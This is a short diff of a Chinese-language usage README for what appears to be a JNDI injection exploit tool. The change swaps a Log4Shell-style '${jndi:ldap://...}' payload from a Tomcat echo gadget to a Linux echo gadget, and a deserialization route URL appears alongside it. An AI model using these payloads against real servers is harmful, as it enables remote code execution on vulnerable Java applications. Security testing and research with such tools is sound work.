@@ -159,7 +159,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 + JNDI-Injection-Exploit 用法：
 + 不需要参数时
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-EX-TomcatEcho}
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-EX-LinuxEcho1}
 ```
 + 需要参数时
 ```
